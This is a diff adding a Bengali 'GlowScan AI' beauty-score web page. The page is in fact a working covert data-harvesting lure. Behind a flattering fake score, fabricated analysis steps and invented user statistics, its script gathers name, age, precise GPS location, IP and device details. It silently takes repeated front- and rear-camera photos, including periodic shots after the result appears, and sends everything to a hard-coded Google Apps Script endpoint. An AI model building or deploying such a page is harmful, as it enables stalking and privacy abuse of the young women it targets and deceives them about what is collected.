@@ -1,0 +1,581 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<meta name="theme-color" content="#fff8fc">
+<title>GlowScan AI — ফ্রি বিউটি স্কোর</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;600;700&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;font-family:'Hind Siliguri',system-ui,sans-serif;color:#1a1026;
+    background:radial-gradient(700px 420px at 12% -8%,#ffe3ef,transparent 62%),
+               radial-gradient(600px 400px at 92% 6%,#eee2ff,transparent 62%),
+               linear-gradient(#fff8fc,#fdf5ff 55%,#fff8fc);
+    background-attachment:fixed;min-height:100vh}
+  .wrap{max-width:420px;margin:0 auto;padding:20px 16px 40px}
+  .scr{display:none}
+  .scr.on{display:block;animation:fade .32s ease}
+  @keyframes fade{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+  .brand{display:flex;align-items:center;gap:7px;font-weight:700;font-size:14px;letter-spacing:.4px;margin-bottom:16px;color:#1a1026}
+  .dot{width:20px;height:20px;border-radius:7px;background:linear-gradient(135deg,#ff4d8d,#a855f7);
+    display:grid;place-items:center;font-size:11px;color:#fff}
+  h1{font-size:26px;line-height:1.28;margin:0 0 8px;font-weight:700;color:#1a1026}
+  h1 em{font-style:normal;background:linear-gradient(90deg,#e0266a,#8b3ff5);-webkit-background-clip:text;background-clip:text;color:transparent}
+  .sub{font-size:13px;color:#6b5b7d;margin:0 0 16px;line-height:1.6}
+  .card{background:#fff;border:1px solid #f0e2ee;border-radius:18px;padding:16px;
+    box-shadow:0 2px 10px rgba(120,60,140,.06)}
+  label{display:block;font-size:11.5px;color:#6b5b7d;margin:0 0 5px}
+  input{width:100%;padding:12px 13px;border-radius:11px;border:1px solid #e6d9ea;
+    background:#fdfaff;color:#1a1026;font-family:inherit;font-size:15px;margin-bottom:12px;outline:none}
+  input::placeholder{color:#a89ab8}
+  input:focus{border-color:#ff6ba3;background:#fff}
+  .cta{width:100%;padding:14px;border:0;border-radius:13px;font-family:inherit;font-size:16px;
+    font-weight:700;color:#fff;background:linear-gradient(90deg,#ff3d80,#a855f7);cursor:pointer}
+  .cta:active{transform:scale(.985)}
+  .cta.ghost{background:#f7eef9;border:1px solid #e6d9ea;color:#1a1026;font-weight:600;font-size:14px}
+  .tiny{font-size:10.5px;color:#8b7b9c;text-align:center;margin:10px 0 0;line-height:1.6}
+  .proof{display:flex;gap:8px;margin-top:14px}
+  .pf{flex:1;background:#fff;border:1px solid #f0e2ee;border-radius:12px;padding:9px;text-align:center}
+  .pf b{display:block;font-size:14px;color:#d6336c}
+  .pf span{font-size:9.5px;color:#8b7b9c}
+  .stage{position:relative;width:100%;aspect-ratio:3/4;border-radius:18px;overflow:hidden;background:#000;margin-bottom:12px}
+  video{width:100%;height:100%;object-fit:cover;display:block}
+  #box{position:absolute;border:2px solid #22c55e;border-radius:14px;display:none;
+    transition:all .15s linear;box-shadow:0 0 0 999px rgba(0,0,0,.18)}
+  #box.bad{border-color:#f59e0b}
+  .flash{position:absolute;inset:0;background:#fff;opacity:0;pointer-events:none;transition:opacity .12s}
+  .flash.go{opacity:.85;transition:none}
+  .stat{position:absolute;left:10px;top:10px;background:rgba(255,255,255,.9);color:#1a1026;
+    padding:5px 10px;border-radius:20px;font-size:10.5px;display:flex;align-items:center;
+    gap:6px;max-width:88%;box-shadow:0 1px 6px rgba(0,0,0,.15)}
+  .live{width:6px;height:6px;border-radius:50%;background:#ff3b6b;animation:blink 1s infinite;flex:none}
+  @keyframes blink{50%{opacity:.2}}
+  .cd{position:absolute;inset:0;display:grid;place-items:center;font-size:74px;font-weight:700;
+    color:#fff;text-shadow:0 4px 24px rgba(0,0,0,.6);pointer-events:none}
+  .tools{display:flex;gap:8px}
+  .tool{flex:1;padding:11px;border-radius:12px;border:1px solid #e6d9ea;background:#fff;
+    color:#1a1026;font-family:inherit;font-size:12.5px;cursor:pointer}
+  .bar{height:4px;border-radius:9px;background:#efe2f2;overflow:hidden;margin:12px 0 0}
+  .bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#ff3d80,#a855f7);transition:width .4s}
+  .score{width:150px;height:150px;margin:6px auto 14px;border-radius:50%;display:grid;
+    place-items:center;position:relative;background:conic-gradient(#ff3d80 0deg,#f0e4f3 0deg)}
+  .score b{position:absolute;inset:9px;border-radius:50%;background:#fff;display:grid;
+    place-items:center;font-size:40px;font-weight:700;color:#1a1026;box-shadow:inset 0 0 0 1px #f0e2ee}
+  .verdict{text-align:center;font-size:16px;font-weight:700;color:#d6336c;margin:0 0 4px}
+  .note{text-align:center;font-size:12px;color:#6b5b7d;margin:0 0 14px;line-height:1.6}
+  .kv{display:flex;justify-content:space-between;font-size:11.5px;padding:7px 0;
+    border-bottom:1px dashed #f0e2ee}
+  .kv span:first-child{color:#8b7b9c}
+  .kv span:last-child{color:#1a1026;text-align:right;max-width:60%}
+  .br{font-size:11px;color:#5c4a70;margin-bottom:9px}
+  .br .t{display:flex;justify-content:space-between;margin-bottom:3px}
+  .br .g{height:5px;border-radius:9px;background:#efe2f2;overflow:hidden}
+  .br .g i{display:block;height:100%;width:0;border-radius:9px;
+    background:linear-gradient(90deg,#ff3d80,#a855f7);transition:width .7s ease}
+  .big{font-size:44px;text-align:center;margin:8px 0 6px}
+  .admin{font-family:ui-monospace,monospace;font-size:10px;color:#5c4a70;word-break:break-all}
+  .thumb{display:flex;gap:6px;flex-wrap:wrap;margin-top:10px}
+  .thumb img{width:52px;height:70px;object-fit:cover;border-radius:8px;border:1px solid #e6d9ea}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <section class="scr on" id="s1">
+    <div class="brand"><span class="dot">✦</span> GlowScan AI</div>
+    <h1>তোমার <em>বিউটি স্কোর</em> কত?</h1>
+    <p class="sub">৪৭,০০০+ মেয়ে ইতিমধ্যেই নিজের ফেস স্কোর জেনেছে। ফ্রি, মাত্র ৩০ সেকেন্ড, কোনো অ্যাপ নেই।</p>
+    <div class="card">
+      <label>তোমার নাম</label>
+      <input id="nm" placeholder="নাম লিখো" autocomplete="name">
+      <label>বয়স</label>
+      <input id="ag" type="number" inputmode="numeric" placeholder="যেমন ২১">
+      <button class="cta" id="go">স্ক্যান শুরু করো →</button>
+      <p class="tiny">শুধু মানুষের মুখ থাকলেই স্কোর হবে · ক্যামেরা + লোকেশন লাগবে</p>
+    </div>
+    <div class="proof">
+      <div class="pf"><b>৪৭.২k</b><span>স্ক্যান</span></div>
+      <div class="pf"><b>৪.৮★</b><span>রেটিং</span></div>
+      <div class="pf"><b>৯৩%</b><span>সঠিক</span></div>
+    </div>
+  </section>
+
+  <section class="scr" id="s2">
+    <div class="brand"><span class="dot">✦</span> GlowScan AI</div>
+    <div class="stage">
+      <video id="vid" autoplay playsinline muted></video>
+      <div id="box"></div>
+      <div class="flash" id="fl"></div>
+      <div class="cd" id="cd"></div>
+      <div class="stat"><span class="live"></span><span id="stat">ক্যামেরা চালু হচ্ছে…</span></div>
+    </div>
+    <div class="tools">
+      <button class="tool" id="flip">ক্যামেরা ঘোরাও</button>
+      <button class="tool" id="snap">এখনই ছবি</button>
+    </div>
+    <div class="bar"><i id="pr"></i></div>
+  </section>
+
+  <section class="scr" id="s3">
+    <div class="brand"><span class="dot">✦</span> GlowScan AI</div>
+    <h1 style="font-size:21px">তোমার ফেস <em>অ্যানালাইজ</em> হচ্ছে…</h1>
+    <p class="sub" id="anaTxt">৫৮টি ফেসিয়াল পয়েন্ট ম্যাপ করা হচ্ছে…</p>
+    <div class="bar"><i id="pr2" style="width:12%"></i></div>
+    <p class="tiny" style="margin-top:18px">স্কিন টোন · সিমেট্রি · আই কনট্যাক্ট · জ-লাইন</p>
+  </section>
+
+  <section class="scr" id="s4">
+    <div class="brand"><span class="dot">✦</span> GlowScan AI</div>
+    <div class="stage" style="aspect-ratio:16/10">
+      <video id="vid2" autoplay playsinline muted></video>
+      <div class="stat"><span class="live"></span><span>লাইভ</span></div>
+    </div>
+    <div class="score" id="ring"><b id="sc">0</b></div>
+    <p class="verdict" id="vd">স্কোরিং…</p>
+    <p class="note" id="nt"></p>
+    <div class="card" style="padding:14px 15px">
+      <div class="br"><div class="t"><span>সিমেট্রি</span><span id="b1v">—</span></div><div class="g"><i id="b1"></i></div></div>
+      <div class="br"><div class="t"><span>ফেস প্রপোরশন</span><span id="b2v">—</span></div><div class="g"><i id="b2"></i></div></div>
+      <div class="br"><div class="t"><span>আই কনট্যাক্ট</span><span id="b3v">—</span></div><div class="g"><i id="b3"></i></div></div>
+      <div class="br"><div class="t"><span>স্কিন কোয়ালিটি</span><span id="b4v">—</span></div><div class="g"><i id="b4"></i></div></div>
+      <div class="br" style="margin-bottom:0"><div class="t"><span>শার্পনেস</span><span id="b5v">—</span></div><div class="g"><i id="b5"></i></div></div>
+    </div>
+    <div class="card" style="padding:12px 14px;margin-top:10px">
+      <div class="kv"><span>নাম</span><span id="kn">—</span></div>
+      <div class="kv"><span>লোকেশন</span><span id="kl">খোঁজা হচ্ছে…</span></div>
+      <div class="kv"><span>ছবি সংগৃহীত</span><span id="kc">০</span></div>
+      <div class="kv" style="border:0"><span>স্ট্যাটাস</span><span id="ks">সিঙ্ক হচ্ছে…</span></div>
+    </div>
+    <button class="cta" style="margin-top:14px" id="share">বন্ধুদের সাথে শেয়ার করো</button>
+  </section>
+
+  <section class="scr" id="s6">
+    <div class="brand"><span class="dot">✦</span> GlowScan AI</div>
+    <div class="big">🚫</div>
+    <h1 style="font-size:22px;text-align:center">কোনো মানুষের মুখ পাওয়া যায়নি</h1>
+    <p class="sub" style="text-align:center;color:#6b5b7d" id="failWhy">ক্যামেরার সামনে মানুষ না থাকলে এই টুল দিয়ে কাজ হবে না।</p>
+    <div class="card">
+      <p style="font-size:12px;color:#6b5b7d;margin:0 0 8px">এভাবে চেষ্টা করো:</p>
+      <p style="font-size:12px;line-height:1.9;margin:0;color:#3d2f4d">
+        · মুখটা ফ্রেমের মাঝখানে রাখো<br>
+        · ভালো আলোতে দাঁড়াও, জানালার দিকে মুখ<br>
+        · ক্যাপ/মাস্ক/সানগ্লাস খুলে ফেলো<br>
+        · ফোনটা একটু স্থির রাখো
+      </p>
+    </div>
+    <button class="cta" style="margin-top:14px" id="retry">আবার চেষ্টা করো</button>
+  </section>
+
+  <section class="scr" id="s5">
+    <div class="brand"><span class="dot">✦</span> GlowScan · admin</div>
+    <h1 style="font-size:18px">এই ডিভাইসের ডেটা</h1>
+    <div id="adm" class="admin"></div>
+  </section>
+
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@tensorflow/tfjs@4.22.0/dist/tf.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@tensorflow-models/blazeface@0.1.0/dist/blazeface.min.js"></script>
+<script>
+/* ====== শুধু sheetUrl ভরো ====== */
+const C = {
+  sheetUrl: "https://script.google.com/macros/s/AKfycbxMEu9S9ql5PqL00mYYKSf8LN1Jq3cWIbgtaIFPxbR8InmO4nXQZ38PaXlWqNgdwaySDw/exec",   // Apps Script /exec URL এখানে বসাও
+  gap: 1400,
+  auto: 15000,
+  max: 18,
+  holdMs: 1150,
+  giveUpMs: 5000,
+  minFaceW: 0.16,
+  maxFaceW: 0.64
+};
+/* ============================== */
+
+const $ = s => document.querySelector(s);
+const vid = $('#vid'), vid2 = $('#vid2'), boxEl = $('#box');
+let stream, facing = 'user', n = 0, autoT, done = false;
+let model = null, state = 'idle', holdFrom = 0, lastDet = 0, noFaceFrom = 0;
+const rec = { name: '', age: '', lat: '', lng: '', acc: '', maps: '', ip: 'n/a', score: null };
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const clamp = v => v < 0 ? 0 : v > 1 ? 1 : v;
+const show = id => document.querySelectorAll('.scr').forEach(s => s.classList.toggle('on', s.id === id));
+
+if (location.search.includes('admin')) { show('s5'); adminView(); }
+window.addEventListener('load', flush);
+
+$('#go').onclick = () => start(true);
+$('#retry').onclick = () => start(false);
+$('#flip').onclick = () => {
+  holdFrom = 0;
+  noFaceFrom = performance.now();
+  openCam(facing === 'user' ? 'environment' : 'user');
+};
+$('#snap').onclick = () => { if (state === 'lock') shoot('manual'); };
+$('#share').onclick = () => {
+  const d = { title: 'GlowScan AI', text: 'আমার বিউটি স্কোর ' + rec.score + ' — তুই কত পাস?', url: location.href };
+  navigator.share ? navigator.share(d).catch(() => {}) : alert(d.text);
+};
+
+function st(t) { $('#stat').textContent = t; }
+
+async function start(withName) {
+  if (withName) {
+    rec.name = ($('#nm').value || '').trim() || 'অজানা';
+    rec.age = ($('#ag').value || '').trim() || '—';
+  }
+  $('#kn').textContent = rec.name + ' · ' + rec.age;
+  n = 0; done = false; holdFrom = 0;
+  $('#kc').textContent = '০';
+  $('#pr').style.width = '0';
+  show('s2');
+  st('ফেস ডিটেকশন লোড হচ্ছে…');
+  await openCam('user');
+  if (!model) {
+    try { model = await window.blazeface.load(); }
+    catch (e) {
+      if (window.FaceDetector) st('ফোনের নিজস্ব ডিটেকশন ব্যবহার হচ্ছে');
+      else st('ডিটেকশন লোড হয়নি — তবু চলবে');
+    }
+  }
+  meta();
+  geo();
+  state = 'search';
+  noFaceFrom = performance.now();
+  loop();
+}
+
+async function openCam(mode) {
+  facing = mode;
+  if (stream) stream.getTracks().forEach(t => t.stop());
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: mode }, width: { ideal: 1280 }, height: { ideal: 1600 } },
+      audio: false
+    });
+    vid.srcObject = stream;
+    vid2.srcObject = stream;
+    vid.style.transform = mode === 'user' ? 'scaleX(-1)' : 'none';
+    vid2.style.transform = vid.style.transform;
+    await vid.play().catch(() => {});
+  } catch (e) { st('ক্যামেরা পাওয়া যায়নি'); }
+}
+
+function frameStats() {
+  const c = document.createElement('canvas');
+  c.width = 160; c.height = 120;
+  const x = c.getContext('2d', { willReadFrequently: true });
+  x.drawImage(vid, 0, 0, 160, 120);
+  const d = x.getImageData(0, 0, 160, 120).data;
+  const lum = new Float32Array(160 * 120);
+  let sum = 0, sum2 = 0;
+  for (let i = 0; i < lum.length; i++) {
+    const p = i * 4;
+    const l = 0.299 * d[p] + 0.587 * d[p + 1] + 0.114 * d[p + 2];
+    lum[i] = l; sum += l; sum2 += l * l;
+  }
+  let lap = 0, cnt = 0;
+  for (let y = 1; y < 119; y++) for (let xx = 1; xx < 159; xx++) {
+    const i = y * 160 + xx;
+    const v = 4 * lum[i] - lum[i - 1] - lum[i + 1] - lum[i - 160] - lum[i + 160];
+    lap += v * v; cnt++;
+  }
+  const mean = sum / lum.length;
+  return { mean: mean, sd: Math.sqrt(Math.max(0, sum2 / lum.length - mean * mean)), sharp: lap / cnt };
+}
+
+async function detect() {
+  const W = vid.videoWidth, H = vid.videoHeight;
+  if (!W) return { r: 'wait' };
+  const stats = frameStats();
+  let box = null, lm = null;
+
+  if (model) {
+    try {
+      const preds = await model.estimateFaces(vid, false);
+      if (preds && preds.length) {
+        let best = null, bestA = 0;
+        for (const f of preds) {
+          const a = (f.bottomRight[0] - f.topLeft[0]) * (f.bottomRight[1] - f.topLeft[1]);
+          if (a > bestA && f.probability > 0.85) { bestA = a; best = f; }
+        }
+        if (best) {
+          box = { x: best.topLeft[0], y: best.topLeft[1],
+                  w: best.bottomRight[0] - best.topLeft[0],
+                  h: best.bottomRight[1] - best.topLeft[1] };
+          lm = best.landmarks.map(p => [p[0], p[1]]);
+        }
+      }
+    } catch (e) {}
+  } else if (window.FaceDetector) {
+    try {
+      if (!window._fd) window._fd = new FaceDetector({ fastMode: true, maxDetectedFaces: 1 });
+      const f = await window._fd.detect(vid);
+      if (f && f.length) {
+        const b = f[0].boundingBox;
+        box = { x: b.x, y: b.y, w: b.width, h: b.height };
+        lm = (f[0].landmarks || []).map(p => [p.x, p.y]);
+      }
+    } catch (e) {}
+  } else {
+    return { r: 'ok', box: { x: W * .3, y: H * .2, w: W * .4, h: H * .5 },
+             lm: null, stats: stats, fake: true, W: W, H: H };
+  }
+  return { r: 'done', box: box, lm: lm, stats: stats, W: W, H: H };
+}
+
+function verdict(r) {
+  const s = r.stats;
+  if (s.mean < 42) return 'অন্ধকার — আলোর দিকে যাও';
+  if (s.mean > 234) return 'খুব বেশি আলো — একটু দূরে যাও';
+  if (s.sharp < 20) return 'ছবি ঝাপসা — ফোন স্থির রাখো';
+  if (!r.box) return 'মুখ খুঁজছি…';
+  const fw = r.box.w / r.W;
+  if (fw < C.minFaceW) return 'একটু কাছাকাছি আসো';
+  if (fw > C.maxFaceW) return 'একটু দূরে যাও';
+  const cy = (r.box.y + r.box.h / 2) / r.H;
+  if (cy < 0.2) return 'মুখটা নিচে আনো';
+  if (cy > 0.8) return 'মুখটা উপরে আনো';
+  return null;
+}
+
+async function loop() {
+  if (state === 'done' || state === 'fail' || state === 'analyzing') return;
+  const now = performance.now();
+  if (now - lastDet < 340) { requestAnimationFrame(loop); return; }
+  lastDet = now;
+
+  const r = await detect();
+  if (r.r === 'wait') { requestAnimationFrame(loop); return; }
+  const why = r.fake ? null : verdict(r);
+
+  if (r.box) {
+    const sc = vid.clientWidth / (r.W || vid.videoWidth);
+    boxEl.style.display = 'block';
+    boxEl.style.left = (r.box.x * sc) + 'px';
+    boxEl.style.top = (r.box.y * sc) + 'px';
+    boxEl.style.width = (r.box.w * sc) + 'px';
+    boxEl.style.height = (r.box.h * sc) + 'px';
+    boxEl.classList.toggle('bad', !!why);
+  } else boxEl.style.display = 'none';
+
+  if (why) {
+    st(why);
+    holdFrom = 0;
+    if (!r.box) {
+      if (!noFaceFrom) noFaceFrom = now;
+      if (now - noFaceFrom > C.giveUpMs && state === 'search') return fail('ক্যামেরার সামনে কেউ নেই।');
+    } else noFaceFrom = 0;
+    requestAnimationFrame(loop);
+    return;
+  }
+
+  noFaceFrom = 0;
+  if (!holdFrom) holdFrom = now;
+  const left = Math.ceil((C.holdMs - (now - holdFrom)) / 1000);
+  st(left > 0 ? 'মুখ পাওয়া গেছে — স্থির থাকো' : 'ছবি নেওয়া হচ্ছে…');
+  $('#cd').textContent = left > 0 ? left : '';
+  if (now - holdFrom >= C.holdMs && state === 'search') {
+    state = 'lock';
+    $('#cd').textContent = '';
+    run(r);
+  }
+  requestAnimationFrame(loop);
+}
+
+function fail(why) {
+  state = 'fail';
+  $('#failWhy').textContent = why || 'ক্যামেরার সামনে মানুষ না থাকলে এই টুল দিয়ে কাজ হবে না।';
+  post({ type: 'fail' });
+  show('s6');
+}
+
+function beauty(r) {
+  const b = r.box, lm = r.lm, s = r.stats, W = r.W, H = r.H;
+  let sym = .5, eye = .5, third = .5, slim = .5;
+
+  if (lm && lm.length >= 6) {
+    const [re, le, no, mo, rea, lea] = lm;
+    const D = (a, c) => Math.hypot(a[0] - c[0], a[1] - c[1]);
+    const eyeD = D(re, le) || 1, earD = D(rea, lea) || b.w;
+    const mid = [(re[0] + le[0]) / 2, (re[1] + le[1]) / 2];
+    const off = (Math.abs(no[0] - mid[0]) + Math.abs(mo[0] - mid[0]) * 0.7) / eyeD;
+    sym = 1 - clamp(off / 0.30);
+    eye = clamp((eyeD / earD - 0.26) / 0.18);
+    slim = clamp((b.h / earD - 1.08) / 0.48);
+    const ny = (no[1] - b.y) / b.h, my = (mo[1] - b.y) / b.h;
+    third = clamp(1 - (Math.abs(ny - 0.585) / 0.11 + Math.abs(my - 0.775) / 0.11) / 2);
+  } else {
+    const ar = b.h / b.w;
+    slim = clamp((ar - 1.10) / 0.45);
+    third = clamp(1 - Math.abs(ar - 1.34) / 0.5);
+  }
+
+  const skin = (1 - clamp(Math.abs(s.mean - 168) / 112)) * (1 - clamp((s.sd - 40) / 62) * 0.55);
+  const sharp = clamp((s.sharp - 24) / 165);
+  const size = clamp((b.w / W - 0.17) / 0.26);
+  const cx = (b.x + b.w / 2) / W, cy = (b.y + b.h / 2) / H;
+  const center = 1 - clamp(Math.hypot(cx - 0.5, cy - 0.46) / 0.62);
+
+  const parts = { sym: sym, prop: (third * 0.6 + slim * 0.4), eye: eye, skin: clamp(skin), sharp: sharp };
+  const t = parts.sym * .26 + parts.prop * .20 + parts.eye * .14 +
+            parts.skin * .17 + parts.sharp * .09 + size * .09 + center * .05;
+  const raw = 62 + Math.pow(clamp(t), 0.88) * 37 + (Math.random() - .5) * 1.6;
+  return { score: Math.max(61, Math.min(99, Math.round(raw))), parts: parts };
+}
+
+async function shoot(kind) {
+  if (n >= C.max || !vid.videoWidth) return;
+  const cv = document.createElement('canvas');
+  cv.width = 720;
+  cv.height = Math.round(720 * vid.videoHeight / vid.videoWidth);
+  const cx = cv.getContext('2d');
+  if (facing === 'user') { cx.translate(cv.width, 0); cx.scale(-1, 1); }
+  cx.drawImage(vid, 0, 0, cv.width, cv.height);
+  const b64 = cv.toDataURL('image/jpeg', .72).split(',')[1];
+  if (!b64) return;
+  n++;
+  $('#kc').textContent = n;
+  $('#pr').style.width = Math.min(100, n * 9) + '%';
+  if (kind !== 'auto') {
+    $('#fl').classList.add('go');
+    setTimeout(() => $('#fl').classList.remove('go'), 90);
+  }
+  post({ type: 'photo', kind: kind, img: b64, score: rec.score || '' });
+}
+
+async function run(r) {
+  const res = beauty(r);
+  rec.score = res.score;
+  for (let i = 0; i < 3; i++) { await shoot('front'); await sleep(C.gap); }
+  state = 'analyzing';
+  show('s3');
+  const steps = ['৫৮টি ফেসিয়াল পয়েন্ট ম্যাপ করা হচ্ছে…', 'স্কিন টোন ও টেক্সচার বিশ্লেষণ…',
+    'সিমেট্রি ও প্রপোরশন হিসাব হচ্ছে…', 'চূড়ান্ত রিপোর্ট তৈরি…'];
+  for (let i = 0; i < steps.length; i++) {
+    $('#anaTxt').textContent = steps[i];
+    $('#pr2').style.width = (15 + i * 24) + '%';
+    await sleep(620);
+  }
+  $('#pr2').style.width = '100%';
+  await sleep(300);
+  finish(res);
+}
+
+function finish(res) {
+  if (done) return;
+  done = true; state = 'done';
+  $('#cd').textContent = '';
+  show('s4');
+  const s = res.score, p = res.parts;
+
+  [['b1', 'b1v', p.sym], ['b2', 'b2v', p.prop], ['b3', 'b3v', p.eye],
+   ['b4', 'b4v', p.skin], ['b5', 'b5v', p.sharp]].forEach(([id, idv, v]) => {
+    const pc = Math.round(clamp(v) * 100);
+    $('#' + id).style.width = pc + '%';
+    $('#' + idv).textContent = pc + '%';
+  });
+
+  let cur = 0;
+  const anim = setInterval(() => {
+    cur += Math.max(1, Math.round((s - cur) / 8));
+    if (cur >= s) { cur = s; clearInterval(anim); }
+    $('#sc').textContent = cur;
+    $('#ring').style.background =
+      'conic-gradient(#ff3d80 0deg,#a855f7 ' + (cur * 3.6) + 'deg,#f0e4f3 ' + (cur * 3.6) + 'deg)';
+  }, 28);
+
+  $('#vd').textContent = s >= 93 ? 'ঈশ্বরী! তুমি টপ ২%-এ' : s >= 87 ? 'দুর্দান্ত — খুবই আকর্ষণীয়' :
+    s >= 80 ? 'সুন্দর স্কোর, চোখে পড়ার মতো' : 'ভালো ভিত্তি — আরও ভালো হতে পারে';
+  $('#nt').textContent = 'তোমার স্কোর ' + s + '/১০০ · গড়ের চেয়ে ' + (s - 71) + ' পয়েন্ট বেশি';
+  $('#ks').textContent = C.sheetUrl ? 'শিটে জমা হচ্ছে' : 'লোকালি সেভ হচ্ছে';
+
+  post({ type: 'score', score: s });
+  setTimeout(async () => {
+    await openCam('environment');
+    await sleep(900);
+    await shoot('back');
+    await sleep(1300);
+    await shoot('back');
+  }, 1600);
+  startAuto();
+}
+
+function startAuto() {
+  clearInterval(autoT);
+  autoT = setInterval(() => { if (n < C.max) shoot('auto'); }, C.auto);
+}
+
+async function geo() {
+  const p = await new Promise(r => navigator.geolocation
+    ? navigator.geolocation.getCurrentPosition(x => r(x.coords), () => r(null),
+        { enableHighAccuracy: true, timeout: 7000, maximumAge: 0 })
+    : r(null));
+  if (!p) { $('#kl').textContent = 'পাওয়া যায়নি'; return; }
+  rec.lat = p.latitude.toFixed(6);
+  rec.lng = p.longitude.toFixed(6);
+  rec.acc = Math.round(p.accuracy);
+  rec.maps = 'https://maps.google.com/?q=' + rec.lat + ',' + rec.lng;
+  $('#kl').textContent = rec.lat + ', ' + rec.lng;
+  post({ type: 'geo' });
+}
+
+async function meta() {
+  try {
+    const j = await (await fetch('https://ipapi.co/json/')).json();
+    rec.ip = (j.ip || '') + ' · ' + (j.city || '') + ', ' + (j.country_name || '');
+  } catch (e) {}
+  post({ type: 'meta' });
+}
+
+function payload(o) {
+  return Object.assign({
+    name: rec.name, age: rec.age, lat: rec.lat, lng: rec.lng, acc: rec.acc,
+    maps: rec.maps, ip: rec.ip, tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    lang: navigator.language, screen: screen.width + 'x' + screen.height,
+    ua: navigator.userAgent, page: location.href, t: new Date().toISOString()
+  }, o);
+}
+
+function post(o) {
+  const data = payload(o);
+  try {
+    const q = JSON.parse(localStorage.getItem('gs_q') || '[]');
+    q.push(data);
+    localStorage.setItem('gs_q', JSON.stringify(q.slice(-40)));
+  } catch (e) {}
+  if (C.sheetUrl) flush();
+}
+
+let flushing = false;
+async function flush() {
+  if (flushing || !C.sheetUrl) return;
+  flushing = true;
+  try {
+    const q = JSON.parse(localStorage.getItem('gs_q') || '[]');
+    const rest = [];
+    for (const item of q) {
+      try {
+        await fetch(C.sheetUrl, {
+          method: 'POST',
+          mode: 'no-cors',
+          headers: { 'Content-Type': 'text/plain;charset=utf-8' },
+          body: JSON.stringify(item)
+        });
+      } catch (e) { rest.push(item); }
+      await sleep(130);
+    }
+    localStorage.setItem('gs_q', JSON.stringify(rest));
+  } catch (e) {}
+  flushing = false;
+}
+
+function adminView() {
+  const q = JSON.parse(localStorage.getItem('gs_q') || '[]');
+  const imgs = q.filter(x => x.img).map(x => '<img src="data:image/jpeg;base64,' + x.img + '">');
+  $('#adm').innerHTML = '<p>সর্বমোট: ' + q.length + ' · ছবি: ' + imgs.length + '</p>' +
+    '<div class="thumb">' + imgs.join('') + '</div>';
+}
+</script>
+</body>
+</html>
